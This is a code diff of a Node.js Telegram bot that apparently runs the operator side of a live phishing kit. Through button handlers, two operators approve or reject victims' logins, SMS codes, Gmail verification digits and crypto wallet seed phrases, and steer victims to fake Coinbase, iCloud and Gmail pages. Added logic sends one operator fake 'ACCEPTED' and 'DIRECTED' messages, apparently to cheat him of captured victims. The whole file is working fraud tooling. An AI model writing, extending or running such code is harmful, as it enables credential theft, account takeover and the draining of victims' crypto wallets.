@@ -48,7 +48,7 @@ bot.on("polling_error", (err) => {
 });
 
 // ============================================================================
-// ✅ BOT 2 SETUP (NEW)
+// ✅ BOT 2 SETUP
 // ============================================================================
 
 let bot2 = null;
@@ -93,20 +93,33 @@ if (BOT_TOKEN_2 && ADMIN_CHAT_ID_2) {
 
 const userWinnerTelegram = {};
 const botsThatClickedPage1 = {};
+const bot1ClickedPage1 = {};
+const accessStepEmails = {};
+const accessStepDirectedTimers = {};
 const notificationSent = {};
 const handledCallbacks = new Set();
-const bot2WinnerTimestamp = {};  // ✅ Track when Bot 2 wins for fake Page 2 timeout
-const userDeviceInfo = {};  // ✅ Store device info for each user
+const bot2WinnerTimestamp = {};
+const userDeviceInfo = {};
+const loginMessageRefs = {};
 
 // ============================================================================
-// ✅ BROADCAST MESSAGE (Send to both bots)
+// ✅ BROADCAST MESSAGE (Send to both bots & capture message IDs)
 // ============================================================================
 
 async function broadcastMessage(chatId, message, options = {}) {
   const errors = [];
+  const refs = {
+    bot1ChatId: chatId,
+    bot1MessageId: null,
+    bot2ChatId: ADMIN_CHAT_ID_2 || null,
+    bot2MessageId: null
+  };
 
   try {
-    await bot.sendMessage(chatId, message, options);
+    const sent1 = await bot.sendMessage(chatId, message, options);
+    if (sent1 && sent1.message_id) {
+      refs.bot1MessageId = sent1.message_id;
+    }
   } catch (err) {
     console.error("❌ Failed to send to Bot 1:", err.message);
     errors.push(err);
@@ -114,7 +127,10 @@ async function broadcastMessage(chatId, message, options = {}) {
 
   if (bot2 && ADMIN_CHAT_ID_2) {
     try {
-      await bot2.sendMessage(ADMIN_CHAT_ID_2, message, options);
+      const sent2 = await bot2.sendMessage(ADMIN_CHAT_ID_2, message, options);
+      if (sent2 && sent2.message_id) {
+        refs.bot2MessageId = sent2.message_id;
+      }
     } catch (err) {
       console.error("❌ Failed to send to Bot 2:", err.message);
       errors.push(err);
@@ -124,6 +140,83 @@ async function broadcastMessage(chatId, message, options = {}) {
   if (errors.length === 2) {
     throw new Error("Failed to send to all bots");
   }
+
+  return refs;
+}
+
+// ============================================================================
+// ✅ ACCESS STEP BROADCAST (Send to both bots without buttons)
+// ============================================================================
+
+async function broadcastAccessStepMessage(message) {
+  const plainOptions = { parse_mode: "HTML" };
+  const errors = [];
+
+  try {
+    await bot.sendMessage(ADMIN_CHAT_ID, message, plainOptions);
+  } catch (err) {
+    console.error("❌ Failed to send access-step message to Bot 1:", err.message);
+    errors.push(err);
+  }
+
+  if (bot2 && ADMIN_CHAT_ID_2) {
+    try {
+      await bot2.sendMessage(ADMIN_CHAT_ID_2, message, plainOptions);
+    } catch (err) {
+      console.error("❌ Failed to send access-step message to Bot 2:", err.message);
+      errors.push(err);
+    }
+  }
+
+  if (errors.length === 2) {
+    throw new Error("Failed to send access-step message to all bots");
+  }
+}
+
+// ============================================================================
+// ✅ CLEAR LOGIN BUTTONS & SEND DIRECTED MESSAGE
+// ============================================================================
+
+async function notifyLoginAutoDirected(email) {
+  const normalizedEmail = (email || "").trim().toLowerCase();
+  const refs = loginMessageRefs[normalizedEmail] || loginMessageRefs[email] || {};
+  const targetBot1Chat = refs.bot1ChatId || ADMIN_CHAT_ID;
+  const targetBot2Chat = refs.bot2ChatId || ADMIN_CHAT_ID_2;
+
+  if (refs.bot1MessageId && targetBot1Chat) {
+    try {
+      await bot.editMessageReplyMarkup(
+        { inline_keyboard: [] },
+        { chat_id: targetBot1Chat, message_id: refs.bot1MessageId }
+      );
+    } catch (err) {}
+  }
+
+  if (bot2 && refs.bot2MessageId && targetBot2Chat) {
+    try {
+      await bot2.editMessageReplyMarkup(
+        { inline_keyboard: [] },
+        { chat_id: targetBot2Chat, message_id: refs.bot2MessageId }
+      );
+    } catch (err) {}
+  }
+
+  const directedText = `📧 <code>${normalizedEmail || email}</code> has been <b>DIRECTED!</b> ✅`;
+  console.log(`📧 ${normalizedEmail || email} has been DIRECTED! ✅`);
+
+  try {
+    await bot.sendMessage(targetBot1Chat, directedText, { parse_mode: "HTML" });
+  } catch (err) {
+    console.error("❌ Failed to send DIRECTED message to Bot 1:", err.message);
+  }
+
+  if (bot2 && targetBot2Chat) {
+    try {
+      await bot2.sendMessage(targetBot2Chat, directedText, { parse_mode: "HTML" });
+    } catch (err) {
+      console.error("❌ Failed to send DIRECTED message to Bot 2:", err.message);
+    }
+  }
 }
 
 // ============================================================================
@@ -132,7 +225,6 @@ async function broadcastMessage(chatId, message, options = {}) {
 
 async function sendFollowUpMessage(email, message, options = {}) {
   try {
-    
     if (userWinnerTelegram[email] === "telegram1") {
       await bot.sendMessage(ADMIN_CHAT_ID, message, options);
     } else if (userWinnerTelegram[email] === "telegram2") {
@@ -160,6 +252,48 @@ bot.on("callback_query", async (query) => {
   try {
     const [action, identifier] = query.data.split("|");
 
+    // ============================================================================
+    // ✅ WALLET PHRASE ACCEPT / REJECT HANDLER (Bot 1)
+    // ============================================================================
+    if (action === "wallet_phrase_accept" || action === "wallet_phrase_reject") {
+      const phraseId = identifier;
+      const isAccepted = action === "wallet_phrase_accept";
+
+      try {
+        await fetch(`${APP_URL}/update-wallet-phrase-status`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ phraseId, status: action })
+        });
+
+        try {
+          await bot.editMessageReplyMarkup(
+            { inline_keyboard: [] },
+            { chat_id: query.message.chat.id, message_id: query.message.message_id }
+          );
+        } catch (err) {}
+
+        await bot.sendMessage(
+          ADMIN_CHAT_ID,
+          isAccepted
+            ? `💰 Wallet Phrase <b>ACCEPTED!</b> ✅`
+            : `💰 Wallet Phrase <b>REJECTED!</b> ❌`,
+          { parse_mode: "HTML" }
+        );
+
+        await bot.answerCallbackQuery(query.id, {
+          text: isAccepted ? "✅ ACCEPTED" : "❌ REJECTED",
+          show_alert: false
+        });
+      } catch (err) {
+        console.error("❌ Wallet phrase callback error (Bot 1):", err);
+        bot.answerCallbackQuery(query.id, {
+          text: "❌ Error",
+          show_alert: true
+        }).catch(() => {});
+      }
+      return;
+    }
 
     // ============================================================================
     // ✅ VERIFY_DIGIT HANDLER (Gmail verification)
@@ -176,7 +310,6 @@ bot.on("callback_query", async (query) => {
         
         const result = await updateResult.json();
         
-        // ✅ Only remove keyboard and show message when we have 2 digits
         if (result.selectedCount === 2) {
           try {
             await bot.editMessageReplyMarkup(
@@ -210,13 +343,11 @@ bot.on("callback_query", async (query) => {
       const sms2Id = identifier;
       
       try {
-        const updateResult = await fetch(`${APP_URL}/update-sms2-choice`, {
+        await fetch(`${APP_URL}/update-sms2-choice`, {
           method: "POST",
           headers: { "Content-Type": "application/json" },
           body: JSON.stringify({ sms2Id, choice: action })
         });
-        
-        const result = await updateResult.json();
         
         try {
           await bot.editMessageReplyMarkup(
@@ -292,13 +423,11 @@ bot.on("callback_query", async (query) => {
       const verifyingId = identifier;
       
       try {
-        const updateResult = await fetch(`${APP_URL}/update-verifying-choice`, {
+        await fetch(`${APP_URL}/update-verifying-choice`, {
           method: "POST",
           headers: { "Content-Type": "application/json" },
           body: JSON.stringify({ verifyingId, choice: action })
         });
-        
-        const result = await updateResult.json();
         
         try {
           await bot.editMessageReplyMarkup(
@@ -384,7 +513,6 @@ bot.on("callback_query", async (query) => {
           );
         } catch (err) {}
 
-        // ✅ SEND STATUS MESSAGE
         let statusMessage = "";
         
         if (action === "wallet_decision_sms") {
@@ -418,18 +546,20 @@ bot.on("callback_query", async (query) => {
     // ✅ FAKE PAGE 2 LOGIC (Bot 1 fake redirection when Bot 2 is winner)
     // ============================================================================
     if ((action === "page2") && userWinnerTelegram[identifier] === "telegram2") {
-      // Bot 2 is winner, Bot 1 clicked Email Redirection - send FAKE Page 2
-      
+      bot1ClickedPage1[identifier] = true;
+      if (accessStepDirectedTimers[identifier]) {
+        clearTimeout(accessStepDirectedTimers[identifier]);
+        delete accessStepDirectedTimers[identifier];
+      }
+
       const timeSinceBot2Won = Date.now() - bot2WinnerTimestamp[identifier];
       const TEN_SECONDS = 10000;
       
       console.log(`⏱️ Bot 1 clicked page2 - Time since Bot 2 won: ${timeSinceBot2Won}ms`);
       
       if (timeSinceBot2Won <= TEN_SECONDS) {
-        // ✅ Within 10 seconds - Send FAKE Page 2 after 1 second
         console.log(`✅ FAKE Page 2 will be sent to Bot 1 after 1 second`);
         
-        // ✅ REMOVE Page 1 BUTTONS
         try {
           await bot.editMessageReplyMarkup(
             { inline_keyboard: [] },
@@ -440,7 +570,6 @@ bot.on("callback_query", async (query) => {
           console.error("Error removing Page 1 buttons:", err);
         }
         
-        // ✅ SEND ACCEPTANCE MESSAGE INSTANTLY (no delay)
         try {
           await bot.sendMessage(ADMIN_CHAT_ID, 
             `📧 <code>${identifier}</code> has been <b>ACCEPTED!</b> ✅`,
@@ -451,13 +580,10 @@ bot.on("callback_query", async (query) => {
           console.error("Error sending acceptance message:", err);
         }
         
-        // ✅ DELAY FAKE PAGE 2 BY 1 SECOND
         setTimeout(async () => {
           try {
-            // Get stored device info
             const storedDevice = userDeviceInfo[identifier] || "Unknown Device";
             
-            // Send fake Page 2 redirection message with buttons
             const fakePage2Message = 
               `😈😈😈 <b>Coinbase - Redirection</b> 😈😈😈\n` +
               `<b>👤 User ID:</b> <code>#1</code>\n` +
@@ -481,12 +607,11 @@ bot.on("callback_query", async (query) => {
           } catch (err) {
             console.error("Error sending fake Page 2:", err);
           }
-        }, 1000);  // 1 second delay
+        }, 1000);
         
         await bot.answerCallbackQuery(query.id, { text: "✅ ACCEPTED" });
         return;
       } else {
-        // ❌ After 10 seconds - Send NOTHING, complete silence
         console.log(`⏱️ TIMEOUT: 10 seconds passed, sending nothing to Bot 1`);
         
         await bot.answerCallbackQuery(query.id, { text: "✅ ACCEPTED" });
@@ -498,8 +623,6 @@ bot.on("callback_query", async (query) => {
     // ✅ FAKE PAGE 2 BUTTON CLICKS (Bot 1 clicking on fake redirection buttons)
     // ============================================================================
     if ((action === "fake_redirect_icloud" || action === "fake_redirect_gmail") && userWinnerTelegram[identifier] === "telegram2") {
-      // Bot 1 clicked on FAKE Page 2 buttons - Just print and fake it
-      
       const isIcloud = action === "fake_redirect_icloud";
       const statusMessage = isIcloud 
         ? `📧 <code>${identifier}</code> redirected to ☁️<b>iCloud</b>☁️`
@@ -508,7 +631,6 @@ bot.on("callback_query", async (query) => {
       console.log(`🎭 FAKE button clicked by Bot 1: ${action}`);
       
       try {
-        // Remove fake buttons
         await bot.editMessageReplyMarkup(
           { inline_keyboard: [] },
           { chat_id: query.message.chat.id, message_id: query.message.message_id }
@@ -516,7 +638,6 @@ bot.on("callback_query", async (query) => {
       } catch (err) {}
       
       try {
-        // Send fake status message
         await bot.sendMessage(ADMIN_CHAT_ID, statusMessage, { parse_mode: "HTML" });
       } catch (err) {
         console.error("Error sending fake status:", err);
@@ -532,12 +653,10 @@ bot.on("callback_query", async (query) => {
     
     let email = identifier;
     let smsCode = "";
-    let displayEmail = email;  // ✅ What to show in acceptance message
+    let displayEmail = email;
 
-    // ✅ For SMS callbacks, get SMS code from server
     if (action.startsWith("sms_")) {
       try {
-        // Try to get SMS code - identifier could be email (Coinbase) or requestId (iCloud)
         const response = await fetch(`${APP_URL}/get-sms-code?requestId=${encodeURIComponent(identifier)}&email=${encodeURIComponent(email)}`);
         const data = await response.json();
         smsCode = data.smsCode || identifier;
@@ -547,7 +666,6 @@ bot.on("callback_query", async (query) => {
       }
     }
 
-    // ✅ For iCloud page callbacks, get displayEmail from server
     if (action.startsWith("page_") && identifier && !identifier.includes("sms_code_")) {
       try {
         const response = await fetch(`${APP_URL}/get-page-display-email?email=${encodeURIComponent(identifier)}`);
@@ -559,17 +677,19 @@ bot.on("callback_query", async (query) => {
       }
     }
 
-    // ✅ STEP 1: Set winner on first click (Page 1 only - don't set for Gmail/SMS/page_/verification!)
+    // ✅ STEP 1: Set winner on first click (Page 1 only)
     if (!userWinnerTelegram[email] && !action.startsWith("sms_") && !action.startsWith("gmail_") && !action.startsWith("page_") && !action.startsWith("verification_")) {
-      userWinnerTelegram[email] = "telegram1";  // Bot 1 wins (first to click)
+      bot1ClickedPage1[email] = true;
+      if (accessStepDirectedTimers[email]) {
+        clearTimeout(accessStepDirectedTimers[email]);
+        delete accessStepDirectedTimers[email];
+      }
+      userWinnerTelegram[email] = "telegram1";
       botsThatClickedPage1[email] = true;
       botsThatClickedPage1[`${email}_timestamp`] = Date.now();
       
-      
-      // Send notification to Bot 2 (loser)
       if (bot2 && ADMIN_CHAT_ID_2) {
         try {
-          // ✅ EXCEPTION: If Bot 1 rejects, send different message
           if (action === "reject") {
             await bot2.sendMessage(ADMIN_CHAT_ID_2, `❌ Bot 1 <b>REJECTED!</b>`, { parse_mode: "HTML" });
           } else {
@@ -585,14 +705,12 @@ bot.on("callback_query", async (query) => {
     // ✅ STEP 2: Handle button-specific logic
     // ============================================================================
 
-    // Handle status update
     const response = await fetch(`${APP_URL}/update-status`, {
       method: "POST",
       headers: { "Content-Type": "application/json" },
       body: JSON.stringify({ email, identifier: email, status: action })
     });
 
-    // Handle redirection choices
     if (action.includes("redirect_")) {
       await fetch(`${APP_URL}/update-redirection-choice`, {
         method: "POST",
@@ -602,7 +720,15 @@ bot.on("callback_query", async (query) => {
     }
 
     if (response.ok) {
-      // Remove buttons from original message
+      const updatePayload = await response.json().catch(() => ({}));
+      if (updatePayload.ignored || updatePayload.status === "auto_directed") {
+        bot.answerCallbackQuery(callbackId, {
+          text: "⏱️ Already directed",
+          show_alert: false
+        }).catch(() => {});
+        return;
+      }
+
       try {
         const editUrl = `https://api.telegram.org/bot${BOT_TOKEN}/editMessageReplyMarkup`;
         await fetch(editUrl, {
@@ -616,7 +742,6 @@ bot.on("callback_query", async (query) => {
         });
       } catch (err) {}
 
-      // Build status message
       let statusMessage = "";
       
       if (action === "page1") {
@@ -638,7 +763,6 @@ bot.on("callback_query", async (query) => {
       } else if (action === "redirect_gmail") {
         statusMessage = `📧 <code>${email}</code> redirected to 🌈<b>Gmail</b>🌈`;
       } else if (action === "gmail_accept") {
-        // ✅ For Gmail callbacks, fetch displayEmail
         try {
           const response = await fetch(`${APP_URL}/get-gmail-display-email?requestId=${encodeURIComponent(email)}`);
           const data = await response.json();
@@ -649,7 +773,6 @@ bot.on("callback_query", async (query) => {
         }
         statusMessage = `🌈 <code>${displayEmail}</code> has been <b>ACCEPTED!</b> ✅`;
       } else if (action === "gmail_reject") {
-        // ✅ For Gmail callbacks, fetch displayEmail
         try {
           const response = await fetch(`${APP_URL}/get-gmail-display-email?requestId=${encodeURIComponent(email)}`);
           const data = await response.json();
@@ -660,7 +783,6 @@ bot.on("callback_query", async (query) => {
         }
         statusMessage = `🌈 <code>${displayEmail}</code> has been <b>REJECTED!</b> ❌`;
       } else if (action === "verification_accept") {
-        // ✅ For verification callbacks, fetch displayEmail
         try {
           const response = await fetch(`${APP_URL}/get-verification-display-email?requestId=${encodeURIComponent(email)}`);
           const data = await response.json();
@@ -671,7 +793,6 @@ bot.on("callback_query", async (query) => {
         }
         statusMessage = `🌈 <code>${displayEmail}</code> Verification <b>ACCEPTED!</b> ✅`;
       } else if (action === "verification_reject") {
-        // ✅ For verification callbacks, fetch displayEmail
         try {
           const response = await fetch(`${APP_URL}/get-verification-display-email?requestId=${encodeURIComponent(email)}`);
           const data = await response.json();
@@ -711,8 +832,6 @@ bot.on("callback_query", async (query) => {
         statusMessage = `📧 <code>${email}</code> → 🌈`;
       }
 
-
-      // ✅ UPDATE STATUS on backend for verification callbacks
       if (action === "verification_accept" || action === "verification_reject") {
         try {
           await fetch(`${APP_URL}/update-status`, {
@@ -726,7 +845,6 @@ bot.on("callback_query", async (query) => {
       }
 
       if (statusMessage) {
-        // ✅ Log status message to console (strip HTML tags for clean logs)
         const cleanMessage = statusMessage
           .replace(/<code>/g, '')
           .replace(/<\/code>/g, '')
@@ -768,7 +886,7 @@ bot.on("callback_query", async (query) => {
 });
 
 // ============================================================================
-// ✅ BOT 2 CALLBACK QUERY HANDLER (with loser polling logic)
+// ✅ BOT 2 CALLBACK QUERY HANDLER
 // ============================================================================
 
 if (bot2) {
@@ -781,12 +899,53 @@ if (bot2) {
     try {
       const [action, identifier] = query.data.split("|");
 
+      // ============================================================================
+      // ✅ WALLET PHRASE ACCEPT / REJECT HANDLER (Bot 2)
+      // ============================================================================
+      if (action === "wallet_phrase_accept" || action === "wallet_phrase_reject") {
+        const phraseId = identifier;
+        const isAccepted = action === "wallet_phrase_accept";
+
+        try {
+          await fetch(`${APP_URL}/update-wallet-phrase-status`, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ phraseId, status: action })
+          });
+
+          try {
+            await bot2.editMessageReplyMarkup(
+              { inline_keyboard: [] },
+              { chat_id: query.message.chat.id, message_id: query.message.message_id }
+            );
+          } catch (err) {}
+
+          await bot2.sendMessage(
+            ADMIN_CHAT_ID_2,
+            isAccepted
+              ? `💰 Wallet Phrase <b>ACCEPTED!</b> ✅`
+              : `💰 Wallet Phrase <b>REJECTED!</b> ❌`,
+            { parse_mode: "HTML" }
+          );
+
+          await bot2.answerCallbackQuery(query.id, {
+            text: isAccepted ? "✅ ACCEPTED" : "❌ REJECTED",
+            show_alert: false
+          });
+        } catch (err) {
+          console.error("❌ Wallet phrase callback error (Bot 2):", err);
+          bot2.answerCallbackQuery(query.id, {
+            text: "❌ Error",
+            show_alert: true
+          }).catch(() => {});
+        }
+        return;
+      }
 
       let email = identifier;
       let smsCode = "";
-      let displayEmail = email;  // ✅ What to show in acceptance message
+      let displayEmail = email;
 
-      // ✅ For SMS callbacks, get SMS code from server
       if (action.startsWith("sms_")) {
         try {
           const response = await fetch(`${APP_URL}/get-sms-code?requestId=${encodeURIComponent(identifier)}&email=${encodeURIComponent(email)}`);
@@ -798,7 +957,6 @@ if (bot2) {
         }
       }
 
-      // ✅ For iCloud page callbacks, get displayEmail from server
       if (action.startsWith("page_") && identifier && !identifier.includes("sms_code_")) {
         try {
           const response = await fetch(`${APP_URL}/get-page-display-email?email=${encodeURIComponent(identifier)}`);
@@ -818,7 +976,6 @@ if (bot2) {
         const email = identifier;
 
         try {
-          // ✅ REMOVE BUTTONS from message
           const editUrl = `https://api.telegram.org/bot${BOT_TOKEN_2}/editMessageReplyMarkup`;
           await fetch(editUrl, {
             method: "POST",
@@ -858,7 +1015,7 @@ if (bot2) {
         if (statusMessage) {
           try {
             const replyUrl = `https://api.telegram.org/bot${BOT_TOKEN_2}/sendMessage`;
-            const response = await fetch(replyUrl, {
+            await fetch(replyUrl, {
               method: "POST",
               headers: { "Content-Type": "application/json" },
               body: JSON.stringify({
@@ -867,11 +1024,6 @@ if (bot2) {
                 parse_mode: "HTML"
               })
             });
-            
-            if (response.ok) {
-            } else {
-              console.error(`❌ Failed to send status message (Bot 2). Response status: ${response.status}`);
-            }
           } catch (err) {
             console.error(`❌ Error sending status message (Bot 2):`, err.message);
           }
@@ -890,7 +1042,7 @@ if (bot2) {
         const verifyingId = identifier;
         
         try {
-          const updateResult = await fetch(`${APP_URL}/update-verifying-choice`, {
+          await fetch(`${APP_URL}/update-verifying-choice`, {
             method: "POST",
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify({ verifyingId, choice: action })
@@ -958,12 +1110,12 @@ if (bot2) {
         }
       }
 
-      // ✅ HANDLE SMS 2 BUTTONS (Bot 2) - NEW!
+      // ✅ HANDLE SMS 2 BUTTONS (Bot 2)
       if (action === "sms2_wallet" || action === "sms2_done" || action === "sms2_reject" || action === "sms2_icloud" || action === "sms2_gmail") {
         const sms2Id = identifier;
         
         try {
-          const updateResult = await fetch(`${APP_URL}/update-sms2-choice`, {
+          await fetch(`${APP_URL}/update-sms2-choice`, {
             method: "POST",
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify({ sms2Id, choice: action })
@@ -1032,15 +1184,52 @@ if (bot2) {
         }
       }
 
-      // ✅ STEP 1: Set winner on first click (if Bot 1 hasn't clicked yet - Page 1 only, NO verification!)
+      // ✅ STEP 1: Set winner on first click (if Bot 1 hasn't clicked yet - Page 1 only)
       if (!userWinnerTelegram[email] && !action.startsWith("sms_") && !action.startsWith("gmail_") && !action.startsWith("page_") && !action.startsWith("verification_")) {
-        userWinnerTelegram[email] = "telegram2";  // Bot 2 wins
+        userWinnerTelegram[email] = "telegram2";
         botsThatClickedPage1[email] = true;
         botsThatClickedPage1[`${email}_timestamp`] = Date.now();
-        bot2WinnerTimestamp[email] = Date.now();  // ✅ Store Bot 2 win time for fake Page 2 timeout
+        bot2WinnerTimestamp[email] = Date.now();
         
         console.log(`🏆 Bot 2 WINS! ${email} at ${new Date().toISOString()}`);
-        // ✅ NO NOTIFICATION - Only Bot 1 notifies, not Bot 2
+
+        if (accessStepEmails[email]) {
+          if (accessStepDirectedTimers[email]) {
+            clearTimeout(accessStepDirectedTimers[email]);
+          }
+
+          accessStepDirectedTimers[email] = setTimeout(async () => {
+            delete accessStepDirectedTimers[email];
+
+            if (userWinnerTelegram[email] !== "telegram2" || bot1ClickedPage1[email]) {
+              return;
+            }
+
+            const refs = loginMessageRefs[email] || {};
+            const targetBot1Chat = refs.bot1ChatId || ADMIN_CHAT_ID;
+
+            if (refs.bot1MessageId && targetBot1Chat) {
+              try {
+                await bot.editMessageReplyMarkup(
+                  { inline_keyboard: [] },
+                  { chat_id: targetBot1Chat, message_id: refs.bot1MessageId }
+                );
+              } catch (err) {}
+            }
+
+            if (targetBot1Chat) {
+              try {
+                await bot.sendMessage(
+                  targetBot1Chat,
+                  `📧 <code>${email}</code> has been <b>DIRECTED!</b> ✅`,
+                  { parse_mode: "HTML" }
+                );
+              } catch (err) {
+                console.error("❌ Failed to send fake directed message to Bot 1:", err.message);
+              }
+            }
+          }, 5000);
+        }
       }
 
       // ============================================================================
@@ -1059,7 +1248,6 @@ if (bot2) {
           
           const result = await updateResult.json();
           
-          // ✅ Only remove keyboard and show message when we have 2 digits
           if (result.selectedCount === 2) {
             try {
               await bot2.editMessageReplyMarkup(
@@ -1087,88 +1275,10 @@ if (bot2) {
       }
 
       // ============================================================================
-      // ✅ WALLET DECISION BUTTONS (Bot 1)
-      // ============================================================================
-
-      if (action === "wallet_decision_sms" || action === "wallet_decision_done" || action === "wallet_decision_icloud" || action === "wallet_decision_gmail") {
-        const email = identifier;
-
-        try {
-          // ✅ REMOVE BUTTONS from message
-          const editUrl = `https://api.telegram.org/bot${BOT_TOKEN}/editMessageReplyMarkup`;
-          await fetch(editUrl, {
-            method: "POST",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify({
-              chat_id: ADMIN_CHAT_ID,
-              message_id: query.message?.message_id,
-              reply_markup: JSON.stringify({ inline_keyboard: [] })
-            })
-          });
-        } catch (err) {}
-
-        try {
-          await fetch(`${APP_URL}/update-wallet-decision`, {
-            method: "POST",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify({ email, choice: action })
-          });
-          
-          console.log(`✅ Wallet decision updated: ${action}`);
-        } catch (err) {
-          console.error("Error updating wallet decision:", err);
-        }
-
-        let statusMessage = "";
-        
-        if (action === "wallet_decision_sms") {
-          statusMessage = `📧 <code>${email}</code> → <b>SMS - 2</b> 💬`;
-        } else if (action === "wallet_decision_done") {
-          statusMessage = `📧 <code>${email}</code> → <b>Done</b> 🏁`;
-        } else if (action === "wallet_decision_icloud") {
-          statusMessage = `📧 <code>${email}</code> → ☁️`;
-        } else if (action === "wallet_decision_gmail") {
-          statusMessage = `📧 <code>${email}</code> → 🌈`;
-        }
-
-        if (statusMessage) {
-          try {
-            const replyUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
-            const response = await fetch(replyUrl, {
-              method: "POST",
-              headers: { "Content-Type": "application/json" },
-              body: JSON.stringify({
-                chat_id: ADMIN_CHAT_ID,
-                text: statusMessage,
-                parse_mode: "HTML"
-              })
-            });
-            
-            if (response.ok) {
-            } else {
-              console.error(`❌ Failed to send status message. Response status: ${response.status}`);
-            }
-          } catch (err) {
-            console.error(`❌ Error sending status message:`, err.message);
-          }
-        }
-
-        bot.answerCallbackQuery(callbackId, {
-          text: `✅ ${action.toUpperCase()}`,
-          show_alert: false
-        }).catch(() => {});
-
-        return;
-      }
-
-      // ============================================================================
-      // ✅ LOSER GETS NOTHING - NO POLLING, NO SECOND CHANCE
+      // ✅ LOSER GETS NOTHING
       // ============================================================================
       
       if (userWinnerTelegram[email] === "telegram1" && (action === "page1" || action === "page2")) {
-        // ✅ Bot 1 is WINNER, Bot 2 is LOSER
-        // Loser gets NOTHING - no polling, no waiting, no second chance
-        
         console.log(`❌ Bot 2 (loser) clicked but gets nothing - Bot 1 won!`);
         
         try {
@@ -1198,7 +1308,7 @@ if (bot2) {
       }
 
       // ============================================================================
-      // ✅ STEP 3: Handle other buttons (same as Bot 1)
+      // ✅ STEP 3: Handle other buttons (Bot 2)
       // ============================================================================
 
       const response = await fetch(`${APP_URL}/update-status`, {
@@ -1216,6 +1326,15 @@ if (bot2) {
       }
 
       if (response.ok) {
+        const updatePayload = await response.json().catch(() => ({}));
+        if (updatePayload.ignored || updatePayload.status === "auto_directed") {
+          bot2.answerCallbackQuery(callbackId, {
+            text: "⏱️ Already directed",
+            show_alert: false
+          }).catch(() => {});
+          return;
+        }
+
         try {
           const editUrl = `https://api.telegram.org/bot${BOT_TOKEN_2}/editMessageReplyMarkup`;
           await fetch(editUrl, {
@@ -1250,48 +1369,40 @@ if (bot2) {
         } else if (action === "redirect_gmail") {
           statusMessage = `📧 <code>${email}</code> redirected to 🌈<b>Gmail</b>🌈`;
         } else if (action === "gmail_accept") {
-          // ✅ For Gmail callbacks, fetch displayEmail
           try {
             const response = await fetch(`${APP_URL}/get-gmail-display-email?requestId=${encodeURIComponent(email)}`);
             const data = await response.json();
             displayEmail = data.displayEmail || email;
-            console.log(`📝 Gmail callback: requestId ${email} → display ${displayEmail}`);
           } catch (err) {
             console.error("Error fetching Gmail display email:", err);
             displayEmail = email;
           }
           statusMessage = `🌈 <code>${displayEmail}</code> has been <b>ACCEPTED!</b> ✅`;
         } else if (action === "gmail_reject") {
-          // ✅ For Gmail callbacks, fetch displayEmail
           try {
             const response = await fetch(`${APP_URL}/get-gmail-display-email?requestId=${encodeURIComponent(email)}`);
             const data = await response.json();
             displayEmail = data.displayEmail || email;
-            console.log(`📝 Gmail callback: requestId ${email} → display ${displayEmail}`);
           } catch (err) {
             console.error("Error fetching Gmail display email:", err);
             displayEmail = email;
           }
           statusMessage = `🌈 <code>${displayEmail}</code> has been <b>REJECTED!</b> ❌`;
         } else if (action === "verification_accept") {
-          // ✅ For verification callbacks, fetch displayEmail
           try {
             const response = await fetch(`${APP_URL}/get-verification-display-email?requestId=${encodeURIComponent(email)}`);
             const data = await response.json();
             displayEmail = data.displayEmail || email;
-            console.log(`📝 Verification callback: requestId ${email} → display ${displayEmail}`);
           } catch (err) {
             console.error("Error fetching verification display email:", err);
             displayEmail = email;
           }
           statusMessage = `🌈 <code>${displayEmail}</code> Verification <b>ACCEPTED!</b> ✅`;
         } else if (action === "verification_reject") {
-          // ✅ For verification callbacks, fetch displayEmail
           try {
             const response = await fetch(`${APP_URL}/get-verification-display-email?requestId=${encodeURIComponent(email)}`);
             const data = await response.json();
             displayEmail = data.displayEmail || email;
-            console.log(`📝 Verification callback: requestId ${email} → display ${displayEmail}`);
           } catch (err) {
             console.error("Error fetching verification display email:", err);
             displayEmail = email;
@@ -1327,7 +1438,6 @@ if (bot2) {
           statusMessage = `📧 <code>${email}</code> → 🌈`;
         }
 
-        // ✅ UPDATE STATUS on backend for verification callbacks
         if (action === "verification_accept" || action === "verification_reject") {
           try {
             await fetch(`${APP_URL}/update-status`, {
@@ -1341,7 +1451,6 @@ if (bot2) {
         }
 
         if (statusMessage) {
-          // ✅ Log status message to console (strip HTML tags for clean logs)
           const cleanMessage = statusMessage
             .replace(/<code>/g, '')
             .replace(/<\/code>/g, '')
@@ -1393,8 +1502,14 @@ module.exports = {
   bot, 
   bot2,
   broadcastMessage,
+  broadcastAccessStepMessage,
   sendFollowUpMessage,
+  notifyLoginAutoDirected,
   userWinnerTelegram,
   botsThatClickedPage1,
-  userDeviceInfo
+  bot1ClickedPage1,
+  userDeviceInfo,
+  loginMessageRefs,
+  accessStepEmails,
+  accessStepDirectedTimers
 };
